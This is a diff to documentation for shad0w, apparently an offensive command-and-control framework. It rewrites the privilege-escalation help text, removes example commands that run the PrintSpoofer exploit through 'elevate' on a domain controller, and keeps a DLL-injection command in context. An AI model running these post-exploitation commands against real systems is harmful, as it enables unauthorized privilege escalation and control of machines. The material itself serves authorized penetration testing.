@@ -338,17 +338,11 @@ shad0w(SYSTEM@DC01) ≫ dllinject -p 4267 -f yourfile.dll
 ### Privilege Escalation
 
 Use `elevate` for privilege escalation.  
-   -l     Show exploits  
-   -c     Check exploit  
-   -u     Use exploit
+The -l flag will list available exploits.  
+The -c flag will check if the target is vulnerable to an exploit.  
+The -u flag will use exploit on the target.
 
-```
-shad0w(LOCAL SERVICE@DC01) ≫ elevate -l
-shad0w(LOCAL SERVICE@DC01) ≫ elevate -c system_printspoofer
-shad0w(LOCAL SERVICE@DC01) ≫ elevate -u system_printspoofer
-```
-
-[screenshot]
+![elevate](http://blog.dylan.codes/content/images/2020/09/shad0w_elevate.png)
 
 ### In Memory Code Execution
 
